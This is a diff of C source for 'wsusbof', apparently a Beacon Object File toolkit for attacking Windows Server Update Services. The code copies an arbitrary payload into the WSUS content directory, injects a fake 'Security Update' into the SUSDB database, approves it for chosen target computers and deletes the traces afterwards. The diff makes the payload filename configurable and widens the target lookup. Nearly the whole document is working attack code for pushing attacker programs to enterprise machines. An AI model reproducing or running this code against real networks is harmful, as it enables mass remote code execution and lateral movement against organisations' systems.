@@ -1,17 +1,11 @@
 /*
  * wsusbof — WSUS attack toolkit as Beacon Object Files.
- *
- * Actions:
- *   locate                      - dump this host's WSUS server + WU client config
- *   test                        - TDS handshake probe against the local WID pipe
- *   query                       - arbitrary T-SQL against the local WID pipe
- *   create / approve / check / delete - SUSDB update injection (step 2)
  */
 
 #include <windows.h>
 #include "beacon.h"
 
-#define WSUSBOF_BUILD "20261221c-dupmember"
+#define WSUSBOF_BUILD "20261223a-labvalidated"
 
 /* single translation unit: the TDS stack is compiled in with the BOF */
 #include "../tds/tds.c"
@@ -45,13 +39,12 @@ DECLSPEC_IMPORT LONG   WINAPI BCRYPT$BCryptFinishHash(HANDLE, PUCHAR, ULONG, ULO
 #define HALLOC(sz) KERNEL32$HeapAlloc(KERNEL32$GetProcessHeap(), HEAP_ZERO_MEMORY, (SIZE_T)(sz))
 #define HFREE(p)   KERNEL32$HeapFree(KERNEL32$GetProcessHeap(), 0, (p))
 
-/* well-known WSUS constants (Local Update Publisher ecosystem, not tool-specific) */
+/* well-known WSUS constants (Local Update Publisher ecosystem) */
 #define WSUS_REGSETUP       "SOFTWARE\\Microsoft\\Update Services\\Server\\Setup"
 #define PUBLISHER_GUID      "395392a0-19c0-48b7-a927-f7c15066d905"
 #define WIN_CATEGORY_GUID   "0fa1201d-4330-4fa8-8ae9-b877473b6441"
 
 /* ---------------- tiny string helpers (no CRT) ---------------- */
-/* xstrlen/xmemcpy/xmalloc/xfree come from the inlined TDS stack (tds.c) */
 static int xstreq(const char *a, const char *b)
 {
     if (!a || !b) return 0;
@@ -213,12 +206,12 @@ static void usage(void)
     BeaconPrintf(CALLBACK_OUTPUT, "  wsusbof locate                                  : dump WSUS server + WU client config of this host");
     BeaconPrintf(CALLBACK_OUTPUT, "  wsusbof test [pipe] [db]                        : TDS handshake + SELECT @@VERSION over the WID pipe");
     BeaconPrintf(CALLBACK_OUTPUT, "  wsusbof query [pipe] [db] \"<sql>\"              : run arbitrary T-SQL against the WID pipe");
-    BeaconPrintf(CALLBACK_OUTPUT, "  wsusbof create [pipe] [db] <payload> <args> <title> <kb>");
+    BeaconPrintf(CALLBACK_OUTPUT, "  wsusbof create [pipe] [db] <payload> <args> <title> <kb> [fname]");
     BeaconPrintf(CALLBACK_OUTPUT, "              : stage payload + inject update into SUSDB (prints the bundle UpdateID)");
     BeaconPrintf(CALLBACK_OUTPUT, "  wsusbof approve [pipe] [db] <updateid> <computer> [groupname] [approver]");
     BeaconPrintf(CALLBACK_OUTPUT, "              : create/lookup group, add target, approve update (default group: InjectGroup)");
     BeaconPrintf(CALLBACK_OUTPUT, "  wsusbof check [pipe] [db] <updateid> [computer]  : deployment status of an injected update");
-    BeaconPrintf(CALLBACK_OUTPUT, "  wsusbof delete [pipe] [db] <updateid> [computer] [groupname] [keepgroup 0|1]");
+    BeaconPrintf(CALLBACK_OUTPUT, "  wsusbof delete [pipe] [db] <updateid> [computer] [groupname] [keepgroup 0|1] [fname]");
     BeaconPrintf(CALLBACK_OUTPUT, "              : decline + delete update, remove target from group, delete group + staged file");
 }
 
@@ -402,12 +395,7 @@ static void action_locate(void)
     BeaconPrintf(CALLBACK_OUTPUT, "=== locate complete ===");
 }
 
-/* ---------------- test (TDS smoke) ----------------
- * wsusbof test [pipe-name] [database]
- * Opens the WID named pipe, runs the full TDS handshake (PRELOGIN +
- * LOGIN7/SSPI + batch) and prints SELECT @@VERSION. This is the wire-level
- * verification entry point — run it on the WSUS host itself.
- */
+/* ---------------- test (TDS smoke) ---------------- */
 static unsigned short *a2u_alloc(const char *s)
 {
     unsigned int n = xstrlen(s), i;
@@ -470,12 +458,7 @@ static void action_test(datap *parser)
     tds_close(c);
 }
 
-/* ---------------- query (arbitrary T-SQL) ----------------
- * wsusbof query [pipe] [db] "<sql>"
- * Runs any T-SQL batch against the local WID and streams rows. This is
- * the core capability: step-two SUSDB work (schema introspection and the
- * injection sequences) runs through this path.
- */
+/* ---------------- query (arbitrary T-SQL) ---------------- */
 static void row_printer(tds_result *r, unsigned int ncols)
 {
     unsigned int i;
@@ -528,7 +511,7 @@ static void action_query(datap *parser)
 }
 
 /* ================================================================
- * step 2 — SUSDB update injection
+ * SUSDB update injection
  * ================================================================ */
 
 /* run one ASCII SQL batch; on success optionally hand the last-row result
@@ -634,15 +617,20 @@ static int tds_default_connect(const char *pipe, const char *db, tds_conn **out)
                   "SET NUMERIC_ROUNDABORT OFF", NULL);
 }
 
-/* ---------------- create ----------------
- * stages <payload> as <ContentDir>\WsusContent\wuagent.exe, then injects
- * the classic two-level fake update into SUSDB:
- *   inner "update" (CommandLineInstallation handler, rev 202)
- *   -> spImportUpdate, 3x spSaveXmlFragment, spSetBatchURL, spDeploymentAutomation
- *   bundle (rev 204, bundles the inner update)
- *   -> spImportUpdate, 3x spSaveXmlFragment, spDeploymentAutomation
- * prints the bundle UpdateID used by approve/check/delete.
- */
+static int safe_fname(const char *s)
+{
+    const char *p;
+    if (!s || !*s) return 0;
+    for (p = s; *p; p++) {
+        char ch = *p;
+        if (!((ch >= 'a' && ch <= 'z') || (ch >= 'A' && ch <= 'Z') ||
+              (ch >= '0' && ch <= '9') || ch == '.' || ch == '_' || ch == '-'))
+            return 0;
+    }
+    return 1;
+}
+
+/* ---------------- create ---------------- */
 static void action_create(datap *parser)
 {
     char *pipe   = BeaconDataExtract(parser, NULL);
@@ -651,6 +639,7 @@ static void action_create(datap *parser)
     char *pargs  = BeaconDataExtract(parser, NULL);
     char *title  = BeaconDataExtract(parser, NULL);
     char *kb     = BeaconDataExtract(parser, NULL);
+    char *fname  = BeaconDataExtract(parser, NULL);
 
     char *contentdir = NULL, sha1b64[32], sha256b64[56], dstr[16];
     char gupd[40], gbun[40], fqdn[1024];
@@ -665,15 +654,20 @@ static void action_create(datap *parser)
     long revInner = 0, revBundle = 0;
 
     if (!payload || !*payload) {
-        BeaconPrintf(CALLBACK_ERROR, "[!] usage: wsusbof create [pipe] [db] <payload> <args> <title> <kb>");
+        BeaconPrintf(CALLBACK_ERROR, "[!] usage: wsusbof create [pipe] [db] <payload> <args> <title> <kb> [fname]");
         return;
     }
     if (!pargs) pargs = "";
     if (!title || !*title) title = "Security Update";
     if (!kb) kb = "";
+    if (!fname || !*fname) fname = "wuagent.exe";
+    if (!safe_fname(fname)) {
+        BeaconPrintf(CALLBACK_ERROR, "[!] payload filename must be [A-Za-z0-9._-]: %s", fname);
+        return;
+    }
 
-    BeaconPrintf(CALLBACK_OUTPUT, "[*] wsusbof create: payload=%s args=%s title=%s kb=%s",
-                 payload, pargs, title, kb);
+    BeaconPrintf(CALLBACK_OUTPUT, "[*] wsusbof create: payload=%s args=%s title=%s kb=%s fname=%s",
+                 payload, pargs, title, kb, fname);
 
     contentdir = reg_read_str(WSUS_REGSETUP, "ContentDir");
     if (!contentdir || !*contentdir) {
@@ -683,7 +677,7 @@ static void action_create(datap *parser)
     }
     sb_puts(&dst, contentdir);
     if (dst.p && dst.p[dst.len - 1] == '\\') dst.len--;
-    sb_puts(&dst, "\\WsusContent\\wuagent.exe");
+    sb_puts(&dst, "\\WsusContent\\"); sb_puts(&dst, fname);
 
     if (!KERNEL32$CopyFileA(payload, dst.p ? dst.p : "", FALSE)) {
         BeaconPrintf(CALLBACK_ERROR, "[!] failed to stage payload to %s (err %lu: bad payload path / no write access to content dir / not elevated)",
@@ -708,7 +702,6 @@ static void action_create(datap *parser)
     guid_str(&gBundle, gbun);
 
     KERNEL32$GetSystemTime(&st);
-    /* YYYY-MM-DD */
     dstr[0] = '0' + (st.wYear / 1000) % 10;
     dstr[1] = '0' + (st.wYear / 100) % 10;
     dstr[2] = '0' + (st.wYear / 10) % 10;
@@ -750,14 +743,14 @@ static void action_create(datap *parser)
     sb_puts(&q, "\t</upd:ApplicabilityRules>\n");
     sb_puts(&q, "\t<upd:Files>\n");
     sb_puts(&q, "\t\t<upd:File Digest=\""); sb_puts(&q, sha1b64);
-    sb_puts(&q, "\" DigestAlgorithm=\"SHA1\" FileName=\"wuagent.exe\" Size=\""); sb_putd(&q, size);
+    sb_puts(&q, "\" DigestAlgorithm=\"SHA1\" FileName=\""); sb_puts(&q, fname); sb_puts(&q, "\" Size=\""); sb_putd(&q, size);
     sb_puts(&q, "\" Modified=\""); sb_puts(&q, dstr); sb_puts(&q, "T15:26:20.723\">\n");
     sb_puts(&q, "\t\t\t<upd:AdditionalDigest Algorithm=\"SHA256\">"); sb_puts(&q, sha256b64);
     sb_puts(&q, "</upd:AdditionalDigest>\n");
     sb_puts(&q, "\t\t</upd:File>\n\t</upd:Files>\n");
     sb_puts(&q, "\t<upd:HandlerSpecificData xsi:type=\"cmd: CommandLineInstallation\" xmlns:xsi=\"http://www.w3.org/2001/XMLSchema-instance\" xmlns:pub=\"http://schemas.microsoft.com/msus/2002/12/Publishing\">\n");
     sb_puts(&q, "\t\t<cmd:InstallCommand Arguments=\""); sb_put_html2(&q, pargs);
-    sb_puts(&q, "\" Program=\"wuagent.exe\" RebootByDefault=\"false\" DefaultResult=\"Succeeded\" xmlns:cmd=\"http://schemas.microsoft.com/msus/2002/12/UpdateHandlers/CommandLineInstallation\">\n");
+    sb_puts(&q, "\" Program=\""); sb_puts(&q, fname); sb_puts(&q, "\" RebootByDefault=\"false\" DefaultResult=\"Succeeded\" xmlns:cmd=\"http://schemas.microsoft.com/msus/2002/12/UpdateHandlers/CommandLineInstallation\">\n");
     sb_puts(&q, "\t\t\t<cmd:ReturnCode Reboot=\"false\" Result=\"Succeeded\" Code=\"0\" />\n");
     sb_puts(&q, "\t\t</cmd:InstallCommand>\n");
     sb_puts(&q, "\t</upd:HandlerSpecificData>\n");
@@ -796,12 +789,12 @@ static void action_create(datap *parser)
     sb_puts(&q, "\" MinDownloadSize=\""); sb_putd(&q, size);
     sb_puts(&q, "\"&gt;&lt;InstallationBehavior RebootBehavior=\"NeverReboots\" /&gt;&lt;/ExtendedProperties&gt;&lt;Files&gt;&lt;File Digest=\"");
     sb_puts(&q, sha1b64);
-    sb_puts(&q, "\" DigestAlgorithm=\"SHA1\" FileName=\"wuagent.exe\" Size=\""); sb_putd(&q, size);
+    sb_puts(&q, "\" DigestAlgorithm=\"SHA1\" FileName=\""); sb_puts(&q, fname); sb_puts(&q, "\" Size=\""); sb_putd(&q, size);
     sb_puts(&q, "\" Modified=\""); sb_puts(&q, dstr);
     sb_puts(&q, "T15:26:20.723\"&gt;&lt;AdditionalDigest Algorithm=\"SHA256\"&gt;"); sb_puts(&q, sha256b64);
     sb_puts(&q, "&lt;/AdditionalDigest&gt;&lt;/File&gt;&lt;/Files&gt;&lt;HandlerSpecificData type=\"cmd:CommandLineInstallation\"&gt;&lt;InstallCommand Arguments=\"");
     sb_put_html2(&q, pargs);
-    sb_puts(&q, "\" Program=\"wuagent.exe\" RebootByDefault=\"false\" DefaultResult=\"Succeeded\"&gt;&lt;ReturnCode Reboot=\"false\" Result=\"Succeeded\" Code=\"-1\" /&gt;&lt;/InstallCommand&gt;&lt;/HandlerSpecificData&gt;',NULL");
+    sb_puts(&q, "\" Program=\""); sb_puts(&q, fname); sb_puts(&q, "\" RebootByDefault=\"false\" DefaultResult=\"Succeeded\"&gt;&lt;ReturnCode Reboot=\"false\" Result=\"Succeeded\" Code=\"-1\" /&gt;&lt;/InstallCommand&gt;&lt;/HandlerSpecificData&gt;',NULL");
     if (q.oom) { BeaconPrintf(CALLBACK_ERROR, "[!] oom"); goto fail; }
     if (!sql_ok(c, q.p, NULL)) goto fail;
     sb_free(&q);
@@ -810,7 +803,7 @@ static void action_create(datap *parser)
     sb_puts(&q, "exec spSetBatchURL @urlBatch=N'<ROOT><item FileDigest=\""); sb_puts(&q, sha1b64);
     sb_puts(&q, "\" MUURL=\""); sb_puts(&q, ssl ? "https://" : "http://"); sb_puts(&q, fqdn);
     sb_putc(&q, ':'); sb_putd(&q, port);
-    sb_puts(&q, "/Content/wuagent.exe\" USSURL=\"\" /></ROOT>'");
+    sb_puts(&q, "/Content/"); sb_puts(&q, fname); sb_puts(&q, "\" USSURL=\"\" /></ROOT>'");
     if (q.oom) { BeaconPrintf(CALLBACK_ERROR, "[!] oom"); goto fail; }
     if (!sql_ok(c, q.p, NULL)) goto fail;
     sb_free(&q);
@@ -910,9 +903,13 @@ static int get_target_ids(tds_conn *c, const char *computer, char *compid, size_
     tds_result *r = NULL;
     int i;
 
-    sb_puts(&q, "exec spGetComputerTargetByName @fullDomainName = N'");
+    sb_puts(&q, "SELECT ComputerID FROM dbo.tbComputerTarget WHERE FullDomainName = N'");
     sb_put_sql(&q, computer);
-    sb_puts(&q, "'");
+    sb_puts(&q, "' OR FullDomainName LIKE N'%.");
+    sb_put_sql(&q, computer);
+    sb_puts(&q, "' OR FullDomainName LIKE N'");
+    sb_put_sql(&q, computer);
+    sb_puts(&q, ".%'");
     if (q.oom) { sb_free(&q); return 0; }
     if (!sql_ok(c, q.p, &r)) { sb_free(&q); if (r) tds_result_free(r); return 0; }
     sb_free(&q);
@@ -1149,6 +1146,7 @@ static void action_delete(datap *parser)
     char *computer = BeaconDataExtract(parser, NULL);
     char *groupname = BeaconDataExtract(parser, NULL);
     char *keepflag  = BeaconDataExtract(parser, NULL);
+    char *fname     = BeaconDataExtract(parser, NULL);
 
     char compid[64], groupid[40];
     long targetid = 0;
@@ -1158,11 +1156,16 @@ static void action_delete(datap *parser)
     sbuf q = {0}, dst = {0};
 
     if (!updateid || !*updateid) {
-        BeaconPrintf(CALLBACK_ERROR, "[!] usage: wsusbof delete [pipe] [db] <updateid> [computer] [groupname] [keepgroup 0|1]");
+        BeaconPrintf(CALLBACK_ERROR, "[!] usage: wsusbof delete [pipe] [db] <updateid> [computer] [groupname] [keepgroup 0|1] [fname]");
         return;
     }
     if (!groupname || !*groupname) groupname = "InjectGroup";
     keepgroup = (keepflag && keepflag[0] == '1');
+    if (!fname || !*fname) fname = "wuagent.exe";
+    if (!safe_fname(fname)) {
+        BeaconPrintf(CALLBACK_ERROR, "[!] payload filename must be [A-Za-z0-9._-]: %s", fname);
+        return;
+    }
 
     BeaconPrintf(CALLBACK_OUTPUT, "[*] wsusbof delete: update=%s target=%s group=%s keepgroup=%d",
                  updateid, (computer && *computer) ? computer : "(none)", groupname, keepgroup);
@@ -1225,14 +1228,13 @@ static void action_delete(datap *parser)
     if (contentdir && *contentdir) {
         sb_puts(&dst, contentdir);
         if (dst.p && dst.p[dst.len - 1] == '\\') dst.len--;
-        sb_puts(&dst, "\\WsusContent\\wuagent.exe");
+        sb_puts(&dst, "\\WsusContent\\"); sb_puts(&dst, fname);
         if (dst.p && KERNEL32$DeleteFileA(dst.p))
             BeaconPrintf(CALLBACK_OUTPUT, "[+] staged payload removed: %s", dst.p);
         else
             BeaconPrintf(CALLBACK_OUTPUT, "[i] staged payload not removed (absent or locked): %s",
                          dst.p ? dst.p : "(oom)");
     }
-    if (contentdir) HFREE(contentdir);
     BeaconPrintf(CALLBACK_OUTPUT, "[+] delete complete");
 
 out:
